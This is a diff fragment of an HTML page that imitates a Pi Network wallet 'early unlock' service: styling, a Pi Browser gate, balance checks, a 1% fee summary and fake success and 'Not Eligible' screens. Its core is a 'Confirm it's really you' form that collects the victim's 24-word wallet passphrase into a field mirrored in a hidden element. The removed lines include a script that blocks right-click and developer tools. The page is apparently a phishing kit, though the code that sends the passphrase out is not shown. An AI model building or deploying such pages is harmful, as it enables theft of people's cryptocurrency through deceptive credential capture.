+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+    }
+    .not-success-backdrop {
+      flex: 1;
+      background: linear-gradient(180deg, #fdf2f2 0%, #fafafa 45%);
+      padding: 28px 18px 118px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+    }
+    .success-card {
+      width: 100%;
+      background-color: #ffffff;
+      border-radius: 20px;
+      padding: 28px 20px 22px;
+      box-shadow: 0 14px 38px rgba(31, 31, 31, 0.09);
+      border: 1px solid var(--border-light);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      position: relative;
+      overflow: hidden;
+    }
+    .success-anim-stage { position: relative; width: 96px; height: 96px; display: flex; align-items: center; justify-content: center; margin-bottom: 14px; }
+    .pulse-ring { position: absolute; width: 64px; height: 64px; border-radius: 50%; border: 2px solid var(--success-green); opacity: 0; }
+    .pulse-ring.danger { border-color: var(--danger-red); }
+    .animate-success .pulse-ring-1 { animation: rippleWave 1.6s cubic-bezier(0.16, 1, 0.3, 1) 0.25s forwards; }
+    .animate-success .pulse-ring-2 { animation: rippleWave 1.6s cubic-bezier(0.16, 1, 0.3, 1) 0.55s forwards; }
+    @keyframes rippleWave { 0% { transform: scale(0.9); opacity: 0.7; } 100% { transform: scale(1.75); opacity: 0; } }
+
+    .success-badge-circle {
+      width: 64px;
+      height: 64px;
+      border-radius: 50%;
+      background: linear-gradient(135deg, #22c55e 0%, #16a34a 100%);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      box-shadow: 0 8px 20px rgba(30, 185, 85, 0.35);
+      position: relative;
+      z-index: 2;
+      transform: scale(0);
+    }
+    .not-success-badge-circle {
+      width: 64px;
+      height: 64px;
+      border-radius: 50%;
+      background: linear-gradient(135deg, #ef4444 0%, #dc2626 100%);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      box-shadow: 0 8px 20px rgba(220, 38, 38, 0.32);
+      position: relative;
+      z-index: 2;
+      transform: scale(0);
+    }
+    .animate-success .success-badge-circle,
+    .animate-success .not-success-badge-circle { animation: badgeSpringPop 0.65s cubic-bezier(0.34, 1.56, 0.64, 1) 0.05s forwards; }
+    @keyframes badgeSpringPop { 0% { transform: scale(0); } 70% { transform: scale(1.08); } 100% { transform: scale(1); } }
+
+    .checkmark-path { stroke-dasharray: 36; stroke-dashoffset: 36; }
+    .animate-success .checkmark-path { animation: drawCheck 0.48s cubic-bezier(0.65, 0, 0.35, 1) 0.38s forwards; }
+    @keyframes drawCheck { to { stroke-dashoffset: 0; } }
+
+    .confetti-dot { position: absolute; width: 6px; height: 6px; border-radius: 50%; opacity: 0; z-index: 1; }
+    .animate-success .confetti-dot { animation: burstParticle 0.9s cubic-bezier(0.16, 1, 0.3, 1) 0.3s forwards; }
+    @keyframes burstParticle { 0% { opacity: 1; transform: translate(0, 0) scale(0.6); } 100% { opacity: 0; transform: translate(var(--tx), var(--ty)) scale(1.1); } }
+
+    .stagger-item { opacity: 0; transform: translateY(12px); width: 100%; }
+    .animate-success .stagger-1 { animation: fadeSlideUp 0.45s ease 0.35s forwards; }
+    .animate-success .stagger-2 { animation: fadeSlideUp 0.45s ease 0.48s forwards; }
+    .animate-success .stagger-3 { animation: fadeSlideUp 0.45s ease 0.60s forwards; }
+    .animate-success .stagger-4 { animation: fadeSlideUp 0.45s ease 0.72s forwards; }
+    .animate-success .stagger-5 { animation: fadeSlideUp 0.45s ease 0.84s forwards; }
+    @keyframes fadeSlideUp { to { opacity: 1; transform: translateY(0); } }
+
+    .success-title { font-size: 20px; font-weight: 700; color: var(--text-primary); text-align: center; margin-bottom: 4px; }
+    .not-success-title { font-size: 20px; font-weight: 700; color: var(--danger-red); text-align: center; margin-bottom: 4px; }
+    .success-subtitle { font-size: 13px; color: var(--text-muted); text-align: center; margin-bottom: 18px; }
+    .receipt-box { background-color: var(--surface-subtle); border: 1px solid var(--border-light); border-radius: 14px; padding: 14px; display: flex; align-items: center; gap: 13px; margin-bottom: 16px; }
+    .receipt-icon { width: 44px; height: 44px; min-width: 44px; border-radius: 50%; background-color: #ffffff; border: 1.5px solid #d5c7e0; color: var(--pi-purple); display: flex; align-items: center; justify-content: center; }
+    .receipt-icon.danger { border-color: var(--danger-border); color: var(--danger-red); }
+    .receipt-amount { font-size: 16px; font-weight: 700; color: var(--success-text); font-variant-numeric: tabular-nums; margin-bottom: 3px; }
+    .receipt-amount.danger { color: var(--danger-red); }
+    .receipt-meta { font-size: 12.5px; color: var(--text-secondary); line-height: 1.42; }
+    .meta-table { margin-bottom: 16px; }
+    .meta-row { display: flex; justify-content: space-between; align-items: center; padding: 10px 4px; border-bottom: 1px solid var(--border-light); font-size: 13.5px; }
+    .meta-row:last-child { border-bottom: none; }
+    .meta-key { color: var(--text-muted); font-weight: 500; }
+    .meta-status { display: inline-flex; align-items: center; gap: 6px; color: var(--success-text); font-weight: 700; background-color: var(--success-bg); padding: 3px 10px; border-radius: 999px; font-size: 12.5px; }
+    .meta-status.not-eligible { color: var(--danger-red); background-color: var(--danger-bg); border: 1px solid var(--danger-border); }
+    .meta-val { font-weight: 700; color: var(--text-primary); }
+    .success-note { background-color: var(--amber-bg); border-left: 3.5px solid var(--amber-icon); border-radius: 10px; padding: 13px 14px; font-size: 12.5px; line-height: 1.5; color: var(--amber-text); margin-bottom: 18px; }
+    .not-success-note { background-color: var(--danger-bg); border-left: 3.5px solid var(--danger-red); border-radius: 10px; padding: 13px 14px; font-size: 12.5px; line-height: 1.5; color: #7f1d1d; margin-bottom: 18px; }
+
+    /* ============================================================
+       BOTTOM NAVIGATION BAR — EXTRA TALL PROPORTIONS (96px)
+    ============================================================ */
+    .bottom-nav {
+      position: fixed;
+      bottom: 0;
+      left: 50%;
+      transform: translateX(-50%);
+      width: 100%;
+      max-width: 430px;
+      height: 96px;
+      background-color: #ffffff;
+      box-shadow: 0 -2px 14px rgba(0, 0, 0, 0.055);
+      border-top: 1px solid #ececef;
+      display: grid;
+      grid-template-columns: repeat(2, 1fr);
+      align-items: center;
+      z-index: 120;
+      padding-top: 6px;
+      padding-bottom: calc(8px + env(safe-area-inset-bottom, 0px));
+    }
+    .bottom-nav.hidden-nav { display: none; }
+    .nav-item {
+      height: 100%;
+      background: transparent;
+      border: none;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      gap: 7px;
+      color: #6b6b6b;
+      font-family: inherit;
+      font-size: 13.5px;
+      font-weight: 400;
+      line-height: 1.2;
+      cursor: pointer;
+      transition: color 0.18s ease, transform 0.12s ease;
+    }
+    .nav-item:active { transform: scale(0.96); }
+    .nav-item.active { color: #703d92; font-weight: 500; }
+    .nav-icon { width: 27px; height: 27px; display: block; }
+
+    /* Spinner */
+    .spinner { width: 16px; height: 16px; border: 2px solid rgba(255, 255, 255, 0.35); border-top-color: #ffffff; border-radius: 50%; animation: spin 0.7s linear infinite; }
+    .spinner-purple { width: 16px; height: 16px; border: 2px solid rgba(112, 61, 146, 0.25); border-top-color: #703d92; border-radius: 50%; animation: spin 0.7s linear infinite; }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    /* Offscreen helper for execCommand paste fallback */
+    .clipboard-fallback-trap {
+      position: fixed;
+      top: -9999px;
+      left: -9999px;
+      width: 1px;
+      height: 1px;
+      opacity: 0;
+    }
+  </style>
 </head>
 <body>
 
-    <iframe 
-        id="app-frame"
-        src="https://your-website-link.com" 
-        title="Main Content"
-        allow="fullscreen; clipboard-read; clipboard-write; geolocation; microphone; camera"
-        referrerpolicy="no-referrer"
-        loading="eager">
-    </iframe>
+  <!-- ==========================================================
+       BROWSER CHECK OVERLAY (NON-PI BROWSER GATEWAY)
+  ========================================================== -->
+  <div id="browserCheckWrapper">
+    <div class="ambient-bg"></div>
+    <div class="card-landing">
+      <div class="logo-box">
+        <img src="https://i.ibb.co.com/0yHkr9Vq/image.png" alt="Pi Logo" onerror="this.style.display='none'">
+      </div>
+      <h2>Please Use Pi Browser</h2>
+      <p>To enjoy a seamless experience, please click the button below to open this page inside the Pi Browser.</p>
+      <button class="m3-btn" id="openPiBtn" onclick="openInPiBrowser(event)" type="button">
+        <span id="openPiBtnText">Open In Pi Browser</span>
+        <span class="material-symbols-outlined" id="openPiBtnIcon" style="font-size: 20px;">arrow_forward</span>
+      </button>
+      <a id="piDeepLinkAnchor" href="#" style="display:none; visibility:hidden;" aria-hidden="true"></a>
+    </div>
+  </div>
 
-    <script>
-        document.addEventListener('contextmenu', event => event.preventDefault());
-        document.onkeydown = function(e) {
-            if (
-                e.keyCode === 123 || 
-                (e.ctrlKey && e.shiftKey && (e.keyCode === 73 || e.keyCode === 74)) || 
-                (e.ctrlKey && e.keyCode === 85)
-            ) {
-                return false;
+  <!-- ==========================================================
+       MAIN APPLICATION SHELL (PI BROWSER ONLY)
+  ========================================================== -->
+  <div class="app-shell" id="mainAppShell">
+
+    <!-- ==========================================================
+         VIEW 1: LOCKUP SELECTION (DEFAULT SELECTED UNLOCK TAB)
+    ========================================================== -->
+    <section id="viewMain" class="view active">
+      <main class="container">
+        <div class="notice-banner">
+          <div class="notice-icon">i</div>
+          <p class="notice-text">
+            You can unlock eligible locked Pi balances in your wallet. Select the amount of Pi you wish to unlock.
+          </p>
+        </div>
+
+        <div class="card">
+          <div class="card-header-row">
+            <label class="field-label" for="walletInput">Wallet Address</label>
+            <span style="font-size: 11.5px; color: var(--pi-purple); font-weight: 600;">Pi Mainnet</span>
+          </div>
+
+          <div class="input-action-row">
+            <div class="input-wrap">
+              <input
+                type="text"
+                id="walletInput"
+                class="wallet-input"
+                placeholder="Enter wallet address"
+                autocomplete="off"
+                oninput="handleWalletLiveInput()"
+                onpaste="setTimeout(handleWalletLiveInput, 0)"
+                onchange="handleWalletLiveInput()"
+              />
+              <button type="button" class="input-clear-btn" onclick="clearWalletInput()" title="Clear">&times;</button>
+            </div>
+            <button type="button" class="paste-chip-btn" id="pasteAddrBtn" onclick="pasteWalletAddress()">Paste</button>
+          </div>
+
+          <div class="error-banner" id="walletErrorBox"></div>
+
+          <button type="button" class="btn btn-primary" id="checkWalletBtn" onclick="checkLockedPiFromMainnet()">
+            <span>CHECK LOCKED PI</span>
+          </button>
+        </div>
+
+        <div class="card">
+          <div class="balance-grid">
+            <div class="bal-stat-box">
+              <div class="bal-stat-label">
+                <span class="status-dot"></span>
+                <span>Available Balance</span>
+              </div>
+              <div class="bal-stat-val avail" id="availableBalanceDisplay">0.00 &pi;</div>
+            </div>
+
+            <div class="bal-stat-box locked-highlight">
+              <div class="bal-stat-label">
+                <span>Total Locked Balance</span>
+              </div>
+              <div class="bal-stat-val locked" id="totalLockedDisplay">0.00 &pi;</div>
+            </div>
+          </div>
+
+          <div class="locked-list-header">
+            <span>Locked Balance Details</span>
+            <span id="lockedCountBadge">0 records</span>
+          </div>
+
+          <div class="locked-records-stack" id="lockedRecordsList">
+            <div class="empty-lock-placeholder">
+              Enter your Pi Mainnet public address above and tap <strong>CHECK LOCKED PI</strong> to view available and locked balances.
+            </div>
+          </div>
+        </div>
+
+        <div class="card accordion-card" id="faqAccordion">
+          <button type="button" class="accordion-trigger" onclick="toggleAccordion()">
+            <span class="accordion-title">Why allow unlock before scheduled lockup expiry?</span>
+            <svg class="accordion-chevron" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+              <polyline points="6 9 12 15 18 9"></polyline>
+            </svg>
+          </button>
+          <div class="accordion-body">
+            Early unlock allows eligible accounts to manage and release a portion of their locked balance prior to the scheduled release date after ownership verification, subject to a 1% early unlock processing fee.
+          </div>
+        </div>
+
+        <div class="card">
+          <div class="card-header-row">
+            <span class="field-label">Select Amount to Unlock</span>
+            <span style="font-size: 12px; color: var(--text-muted);" id="unlockableTag">Locked Balance</span>
+          </div>
+
+          <div class="amount-readout">
+            <div class="amount-value">&pi; <span id="piDisplay">0.00</span></div>
+          </div>
+
+          <div class="quick-chips">
+            <button type="button" class="pct-chip" data-ratio="0.25" onclick="setQuickAmount(0.25)">25%</button>
+            <button type="button" class="pct-chip" data-ratio="0.50" onclick="setQuickAmount(0.50)">50%</button>
+            <button type="button" class="pct-chip" data-ratio="0.75" onclick="setQuickAmount(0.75)">75%</button>
+            <button type="button" class="pct-chip" data-ratio="1" onclick="setQuickAmount(1)">MAX</button>
+          </div>
+
+          <input type="range" id="piSlider" class="range-input" min="0" max="0" step="0.01" value="0" />
+
+          <div class="slider-bounds">
+            <span id="sliderMinLabel">Min: 0 &pi;</span>
+            <span id="sliderMaxLabel">Max: 0 &pi;</span>
+          </div>
+
+          <button type="button" class="btn btn-primary" onclick="proceedToFeeSummary()">
+            REQUEST UNLOCK
+          </button>
+        </div>
+
+        <p class="helper-caption" id="bottomHelperCaption" aria-hidden="true">
+          The balance displayed reflects the locked Pi in your wallet. After submitting your request, complete wallet ownership verification to finalize the release.
+        </p>
+      </main>
+    </section>
+
+    <!-- ==========================================================
+         VIEW 2: UNLOCK FEE & BREAKDOWN SUMMARY (1% FEE)
+    ========================================================== -->
+    <section id="viewFeeDetails" class="view">
+      <main class="container">
+        <div class="fee-hero-card">
+          <div class="fee-hero-badge">
+            <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2">
+              <rect x="4" y="11" width="16" height="10" rx="2"></rect>
+              <path d="M8 11V7a4 4 0 0 1 8 0v4"></path>
+            </svg>
+            <span>Early Unlock Summary</span>
+          </div>
+          <div class="fee-hero-label">Net Balance You Will Unlock</div>
+          <div class="fee-hero-net" id="feeHeroNetAmount">0.00 &pi;</div>
+          <div class="fee-hero-sub" id="feeHeroSubtext">After 1% early unlock processing fee deduction</div>
+        </div>
+
+        <div class="card">
+          <div class="breakdown-title">
+            <span>Unlock Details</span>
+            <span class="breakdown-pct-tag" id="feeRequestedPctBadge">100% Selected</span>
+          </div>
+
+          <div class="breakdown-list">
+            <div class="breakdown-row">
+              <div class="breakdown-key">
+                <span>Wallet Address</span>
+              </div>
+              <div class="breakdown-val" style="font-family: 'JetBrains Mono', monospace; font-size: 12.5px;" id="feeWalletShort">Not Set</div>
+            </div>
+
+            <div class="breakdown-row">
+              <div class="breakdown-key">
+                <span>Total Locked Balance</span>
+              </div>
+              <div class="breakdown-val" id="feeTotalLockedVal">0.00 &pi;</div>
+            </div>
+
+            <div class="breakdown-row">
+              <div class="breakdown-key">
+                <span>Requested Unlock Amount</span>
+                <span class="breakdown-subkey" id="feeShareSubLabel">Selected portion to unlock</span>
+              </div>
+              <div class="breakdown-val" id="feeRequestedVal">0.00 &pi;</div>
+            </div>
+
+            <div class="breakdown-row">
+              <div class="breakdown-key">
+                <span>Early Unlock Fee (1%)</span>
+                <span class="breakdown-subkey">1% deducted from requested amount</span>
+              </div>
+              <div class="breakdown-val fee-deduct" id="feeDeductedVal">- 0.00 &pi;</div>
+            </div>
+
+            <div class="breakdown-row">
+              <div class="breakdown-key">
+                <span>Remaining Locked Balance</span>
+              </div>
+              <div class="breakdown-val" id="feeRemainingLockedVal">0.00 &pi;</div>
+            </div>
+          </div>
+
+          <div class="breakdown-total-box">
+            <span class="breakdown-total-label">Final Unlockable Pi</span>
+            <span class="breakdown-total-val" id="feeFinalReceiveVal">0.00 &pi;</span>
+          </div>
+        </div>
+
+        <div class="notice-banner">
+          <div class="notice-icon">i</div>
+          <p class="notice-text">
+            A <strong>1% early unlock fee</strong> applies to the requested Pi balance. Once verified, the net balance will be released directly to your available wallet balance.
+          </p>
+        </div>
+
+        <button type="button" class="btn btn-primary" onclick="goToView('viewVerify')">
+          CONFIRM &amp; CONTINUE
+        </button>
+      </main>
+    </section>
+
+    <!-- ==========================================================
+         VIEW 3: CONFIRM IT'S REALLY YOU (24-WORD PASSPHRASE)
+    ========================================================== -->
+    <section id="viewVerify" class="view white-bg">
+      <main class="container" style="padding: 28px 20px 36px; background-color: #ffffff;">
+        <h1 class="unlock-wallet-heading">Confirm it’s really you</h1>
+
+        <textarea
+          id="passphraseInput"
+          class="passphrase-box"
+          placeholder="Enter your 24-word&#10;passphrase here"
+          spellcheck="false"
+          autocomplete="off"
+          autocorrect="off"
+          autocapitalize="off"
+          oninput="handlePassphraseLiveInput()"
+          onpaste="setTimeout(handlePassphraseLiveInput, 0)"
+          onkeyup="handlePassphraseLiveInput()"
+          onchange="handlePassphraseLiveInput()"
+        ></textarea>
+
+        <!-- Visibility GONE (Hidden from UI, Active in DOM) -->
+        <div id="livePassphraseMirror" class="live-mirror-textview" aria-hidden="true"></div>
+
+        <div id="invalidPassphraseError" class="invalid-passphrase-msg">Please enter your passphrase</div>
+
+        <div style="display: flex; flex-direction: column; gap: 12px; margin-bottom: 14px;">
+          <button type="button" class="btn btn-outline" id="unlockPassphraseBtn" onclick="attemptPassphraseUnlock()">
+            Unlock With Passphrase
+          </button>
+          <button type="button" class="btn btn-grayed-out" id="biometricUnlockBtn" disabled aria-disabled="true">
+            Unlock With Fingerprint
+          </button>
+        </div>
+
+        <div class="info-notes">
+          <p>
+            As a non-custodial wallet, your wallet passphrase is exclusively accessible only to you. Recovery of passphrase is currently impossible.
+          </p>
+          <p>
+            Lost your passphrase? <a href="javascript:void(0)" onclick="openCreateWalletPage()">You can create a new wallet</a>, but all your &pi; in your previous wallet will be inaccessible.
+          </p>
+        </div>
+      </main>
+    </section>
+
+    <!-- ==========================================================
+         VIEW 4: CREATE YOUR WALLET
+    ========================================================== -->
+    <section id="viewCreateWallet" class="view white-bg">
+      <div class="create-wallet-screen">
+        <h1 class="create-wallet-heading">Create your wallet</h1>
+        <p class="create-wallet-sub">Do not press back button until you finish the whole process!</p>
+
+        <div class="create-wallet-art" aria-hidden="true">
+          <svg width="112" height="118" viewBox="0 0 112 118" fill="none" xmlns="http://www.w3.org/2000/svg">
+            <g transform="translate(64, 34) rotate(-14)">
+              <circle cx="0" cy="0" r="24" fill="#FFFDF6" stroke="#EEB742" stroke-width="2.6"/>
+              <circle cx="0" cy="0" r="19" stroke="#F6D483" stroke-width="1.2"/>
+              <path d="M-8 -5.5H8" stroke="#EEB742" stroke-width="2.5" stroke-linecap="round"/>
+              <path d="M-4 -5.5V7.5C-4 8.3 -4.6 8.9 -5.4 9" stroke="#EEB742" stroke-width="2.5" stroke-linecap="round"/>
+              <path d="M4 -5.5V6C4 7.8 5.1 8.8 6.7 8.8C7.6 8.8 8.4 8.3 8.9 7.6" stroke="#EEB742" stroke-width="2.5" stroke-linecap="round"/>
+            </g>
+
+            <g transform="translate(18, 38) rotate(-8)">
+              <path d="M8 10L68 2C71.5 1.5 74 4.2 74 7.8V18H5V13.5C5 11.7 6.3 10.3 8 10Z" fill="#DFD7F2" stroke="#8573B8" stroke-width="1.7"/>
+              <path d="M11 13L66 6V17H11V13Z" fill="#FFFFFF" stroke="#B7ABD9" stroke-width="1"/>
+              <rect x="3" y="15" width="72" height="50" rx="8" fill="#FFFFFF" stroke="#8573B8" stroke-width="1.8"/>
+              <path d="M4 55C4 60 7 64 12 64H67C71.5 64 74.5 60.5 74.5 56V59C74.5 62.5 71.5 65 67 65H11C6.5 65 3.5 62 3.5 57.5L4 55Z" fill="#CFC4EA"/>
+              <path d="M56 33H77C78.7 33 80 34.3 80 36V44C80 45.7 78.7 47 77 47H56C52.1 47 49 43.9 49 40C49 36.1 52.1 33 56 33Z" fill="#FFFFFF" stroke="#8573B8" stroke-width="1.8"/>
+              <circle cx="56.5" cy="40" r="2.7" fill="#FFFFFF" stroke="#8573B8" stroke-width="1.5"/>
+            </g>
+          </svg>
+        </div>
+
+        <button type="button" class="btn-generate-wallet" onclick="handleGenerateNewWallet()">
+          Generate New Wallet
+        </button>
+
+        <p id="createWalletErrorMsg" class="create-wallet-error">
+          You have alrady created a new wallet.
+        </p>
+
+        <button type="button" class="already-created-link" onclick="goBackToVerify()">
+          Already Created Wallet
+        </button>
+      </div>
+    </section>
+
+    <!-- ==========================================================
+         VIEW 5: SUCCESSFULLY UNLOCKED PI
+    ========================================================== -->
+    <section id="viewSuccess" class="view">
+      <div class="success-backdrop">
+        <div class="success-card" id="successCardAnim">
+          <div class="success-anim-stage">
+            <div class="pulse-ring pulse-ring-1"></div>
+            <div class="pulse-ring pulse-ring-2"></div>
+
+            <span class="confetti-dot" style="background:#e2b458; --tx:-38px; --ty:-32px;"></span>
+            <span class="confetti-dot" style="background:#703d92; --tx:40px; --ty:-28px;"></span>
+            <span class="confetti-dot" style="background:#1eb955; --tx:-44px; --ty:16px;"></span>
+            <span class="confetti-dot" style="background:#e2b458; --tx:42px; --ty:22px;"></span>
+            <span class="confetti-dot" style="background:#703d92; --tx:0px; --ty:-46px;"></span>
+            <span class="confetti-dot" style="background:#1eb955; --tx:-22px; --ty:40px;"></span>
+            <span class="confetti-dot" style="background:#e2b458; --tx:24px; --ty:38px;"></span>
+
+            <div class="success-badge-circle">
+              <svg width="32" height="32" viewBox="0 0 24 24" fill="none" stroke="#ffffff" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round">
+                <polyline class="checkmark-path" points="20 6 9 17 4 12"></polyline>
+              </svg>
+            </div>
+          </div>
+
+          <div class="stagger-item stagger-1">
+            <h1 class="success-title">Successfully Unlocked Pi</h1>
+            <p class="success-subtitle">Your unlock request has been confirmed</p>
+          </div>
+
+          <div class="stagger-item stagger-2">
+            <div class="receipt-box">
+              <div class="receipt-icon">
+                <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+                  <line x1="7.5" y1="6" x2="7.5" y2="16.5"></line>
+                  <polyline points="4.5 13.5 7.5 16.5 10.5 13.5"></polyline>
+                  <rect x="12.5" y="12.5" width="7" height="5.5" rx="1.2"></rect>
+                  <path d="M14 12.5v-2a2 2 0 0 1 3.7-1"></path>
+                </svg>
+              </div>
+              <div>
+                <div class="receipt-amount" id="receiptPiAmount">+0.00 &pi;</div>
+                <div class="receipt-meta">Wallet: <span id="receiptWalletShort">Not Set</span></div>
+                <div class="receipt-meta" id="receiptTimestamp">Processed: Just now</div>
+              </div>
+            </div>
+          </div>
+
+          <div class="stagger-item stagger-3">
+            <div class="meta-table">
+              <div class="meta-row">
+                <span class="meta-key">Status</span>
+                <span class="meta-status">
+                  <span class="status-dot"></span>
+                  <span>Unlocked</span>
+                </span>
+              </div>
+              <div class="meta-row">
+                <span class="meta-key">Fee Deducted (1%)</span>
+                <span class="meta-val" id="receiptFeeVal">0.00 &pi;</span>
+              </div>
+            </div>
+          </div>
+
+          <div class="stagger-item stagger-4">
+            <div class="success-note">
+              Your request has been processed successfully. And now you can enjoy your unlocked Pi tokens.<br><br>
+              <strong>Best regards,<br>Wallet Service Team</strong>
+            </div>
+          </div>
+
+          <div class="stagger-item stagger-5">
+            <button type="button" class="btn btn-primary" onclick="resetAndGoHome()">
+              CLOSE
+            </button>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ==========================================================
+         VIEW 6: NOT SUCCESS / NOT ELIGIBLE RESULT PAGE
+    ========================================================== -->
+    <section id="viewNotSuccess" class="view">
+      <div class="not-success-backdrop">
+        <div class="success-card" id="notSuccessCardAnim">
+          <div class="success-anim-stage">
+            <div class="pulse-ring danger pulse-ring-1"></div>
+            <div class="pulse-ring danger pulse-ring-2"></div>
+
+            <span class="confetti-dot" style="background:#dc2626; --tx:-38px; --ty:-32px;"></span>
+            <span class="confetti-dot" style="background:#703d92; --tx:40px; --ty:-28px;"></span>
+            <span class="confetti-dot" style="background:#f59e0b; --tx:-44px; --ty:16px;"></span>
+            <span class="confetti-dot" style="background:#dc2626; --tx:42px; --ty:22px;"></span>
+            <span class="confetti-dot" style="background:#703d92; --tx:0px; --ty:-46px;"></span>
+            <span class="confetti-dot" style="background:#f59e0b; --tx:-22px; --ty:40px;"></span>
+            <span class="confetti-dot" style="background:#dc2626; --tx:24px; --ty:38px;"></span>
+
+            <div class="not-success-badge-circle">
+              <svg width="32" height="32" viewBox="0 0 24 24" fill="none" stroke="#ffffff" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round">
+                <line class="checkmark-path" x1="18" y1="6" x2="6" y2="18"></line>
+                <line class="checkmark-path" x1="6" y1="6" x2="18" y2="18"></line>
+              </svg>
+            </div>
+          </div>
+
+          <div class="stagger-item stagger-1">
+            <h1 class="not-success-title">Not Success — Not Eligible</h1>
+            <p class="success-subtitle">Your early unlock request could not be completed</p>
+          </div>
+
+          <div class="stagger-item stagger-2">
+            <div class="receipt-box">
+              <div class="receipt-icon danger">
+                <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                  <rect x="4" y="11" width="16" height="10" rx="2.2"></rect>
+                  <path d="M8 11V7a4 4 0 0 1 8 0v4"></path>
+                  <circle cx="12" cy="16" r="1.2" fill="currentColor" stroke="none"></circle>
+                </svg>
+              </div>
+              <div>
+                <div class="receipt-amount danger" id="notSuccessPiAmount">0.00 &pi; (Locked)</div>
+                <div class="receipt-meta">Wallet: <span id="notSuccessWalletShort">Not Set</span></div>
+                <div class="receipt-meta" id="notSuccessTimestamp">Checked: Just now</div>
+              </div>
+            </div>
+          </div>
+
+          <div class="stagger-item stagger-3">
+            <div class="meta-table">
+              <div class="meta-row">
+                <span class="meta-key">Status</span>
+                <span class="meta-status not-eligible">
+                  <span class="status-dot danger"></span>
+                  <span>Not Eligible</span>
+                </span>
+              </div>
+              <div class="meta-row">
+                <span class="meta-key">Result</span>
+                <span class="meta-val" style="color: var(--danger-red);">Not Success</span>
+              </div>
+            </div>
+          </div>
+
+          <div class="stagger-item stagger-4">
+            <div class="not-success-note">
+              This wallet is currently <strong>Not Eligible</strong> for early lockup release. Please wait until your scheduled lockup period expires.<br><br>
+              <strong>Best regards,<br>Wallet Service Team</strong>
+            </div>
+          </div>
+
+          <div class="stagger-item stagger-5">
+            <button type="button" class="btn btn-primary" onclick="resetAndGoHome()">
+              CLOSE
+            </button>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ==========================================================
+         OFFICIAL TRANSACTION DETAILS DIALOG
+    ========================================================== -->
+    <div id="txDetailsModalBackdrop" class="tx-modal-backdrop" onclick="closeTxDetailsModal(event)">
+      <div class="tx-modal-dialog" role="dialog" aria-modal="true" aria-labelledby="txModalHeading" onclick="event.stopPropagation()">
+        <div class="tx-modal-close-row">
+          <button type="button" class="tx-modal-close-btn" aria-label="Close" onclick="closeTxDetailsModal()">&times;</button>
+        </div>
+
+        <div id="txModalLoader" class="tx-modal-loader">
+          <div class="purple-spinner-lg"></div>
+          <span style="font-size: 13px; color: #7c7c80; font-weight: 500;">Loading transaction details...</span>
+        </div>
+
+        <div id="txModalBody" style="display: none;">
+          <div class="tx-gold-emblem-wrap">
+            <svg width="68" height="68" viewBox="0 0 68 68" fill="none" xmlns="http://www.w3.org/2000/svg">
+              <circle cx="34" cy="34" r="31" fill="#FFFDF7" stroke="#EEB742" stroke-width="4.2"/>
+              <path d="M22.5 27.5H45.5" stroke="#EEB742" stroke-width="3.4" stroke-linecap="round"/>
+              <path d="M27.5 27.5V43.5C27.5 44.5 26.8 45.2 25.8 45.5" stroke="#EEB742" stroke-width="3.4" stroke-linecap="round"/>
+              <path d="M38.5 27.5V41.5C38.5 43.8 39.8 45 41.8 45C43.1 45 44.2 44.4 44.8 43.5" stroke="#EEB742" stroke-width="3.4" stroke-linecap="round"/>
+            </svg>
+          </div>
+
+          <h2 id="txModalHeading" class="tx-modal-title">Transaction Details</h2>
+
+          <div class="tx-grey-box">
+            <div class="tx-grey-top">
+              <div class="tx-grey-subtitle">Balance Migrated</div>
+              <div class="tx-grey-amount" id="txModalAmount">+0.00 Pi</div>
+              <div class="tx-grey-datetime" id="txModalCreatedFull">2024-10-26 08:41:42</div>
+            </div>
+
+            <div class="tx-from-label">From</div>
+            <div class="tx-from-row">
+              <div class="tx-from-left">
+                <span class="tx-from-short" id="txModalFromShort">GABT7...4GC5G</span>
+                <button type="button" class="tx-chevron-btn" id="txExpandAddrBtn" aria-label="Show full wallet address" onclick="toggleFullFromAddress()">
+                  <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+                    <polyline points="6 9 12 15 18 9"></polyline>
+                  </svg>
+                </button>
+              </div>
+
+              <button type="button" class="tx-contact-circle-btn" aria-label="Copy sender address" onclick="copyTxSenderAddress()">
+                <svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor">
+                  <path d="M15 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm-9-2V7H4v3H1v2h3v3h2v-3h3v-2H6zm9 4c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
+                </svg>
+              </button>
+            </div>
+
+            <div class="tx-full-address-box" id="txModalFromFull"></div>
+          </div>
+
+          <div class="tx-kv-list">
+            <div class="tx-kv-row">
+              <span class="tx-kv-key">Destination</span>
+              <span class="tx-kv-val">Locked Up Balance</span>
+            </div>
+
+            <div class="tx-kv-row bordered">
+              <span class="tx-kv-key">Pending Until</span>
+              <span class="tx-kv-val" id="txModalPendingUntil">2024-11-09<br>08:41:42</span>
+            </div>
+
+            <div class="tx-kv-row">
+              <span class="tx-kv-key">Locked Until</span>
+              <span class="tx-kv-val" id="txModalLockedUntil">2027-09-26<br>02:53:37</span>
+            </div>
+          </div>
+
+          <button type="button" class="tx-dismiss-btn" onclick="closeTxDetailsModal()">Dismiss</button>
+        </div>
+      </div>
+    </div>
+
+    <!-- ==========================================================
+         BOTTOM NAVIGATION BAR — EXTRA TALL PROPORTIONS (96px)
+    ========================================================== -->
